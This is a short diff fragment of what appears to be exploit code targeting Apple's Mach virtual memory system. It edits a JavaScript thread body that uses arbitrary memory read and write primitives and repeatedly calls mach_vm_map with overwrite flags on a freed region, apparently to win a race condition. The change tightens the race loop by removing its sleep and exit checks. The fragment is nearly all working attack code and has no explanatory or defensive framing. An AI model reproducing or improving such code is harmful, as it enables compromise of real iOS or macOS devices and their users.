@@ -905,16 +905,15 @@
         "uwrite64(heartbeat_ptr, 1n);\n" +
         "cmp8_wait_for_change(go_sync_ptr, 0);\n" +
         "uwrite64(heartbeat_ptr, 2n);\n" +
-        "while (uread64(go_sync_ptr) != 0n) {\n" +
+        "while (true) {\n" +
         "  uwrite64(heartbeat_ptr, uread64(heartbeat_ptr) + 1n);\n" +
-        "  while (uread64(race_sync_ptr) == 0n) { usleep(1n); uwrite64(heartbeat_ptr, uread64(heartbeat_ptr) + 1n); }\n" +
+        "  cmp8_wait_for_change(race_sync_ptr, 0);\n" +
         "  let target_object = uread64(target_object_sync_ptr);\n" +
         "  let target_object_offset = uread64(target_object_offset_sync_ptr);\n" +
         "  let kr = mach_vm_map(mach_task_self(), get_bigint_addr(free_target), free_target_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, target_object, target_object_offset, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);\n" +
         "  uwrite64(overwrite_result_ptr, kr);\n" +
         "  if (kr != KERN_SUCCESS) { uwrite64(heartbeat_ptr, 0xFFFFFFFFn); break; }\n" +
         "  uwrite64(race_sync_ptr, 0n);\n" +
-        "  usleep(1n);\n" +
         "}\n";
       free_thread_jsthread = js_thread_spawn(free_thread_js, free_thread_arg);
       uwrite64(_marker_surface + 0x3F08n, 0x4a5335000000000n); // "JS5"
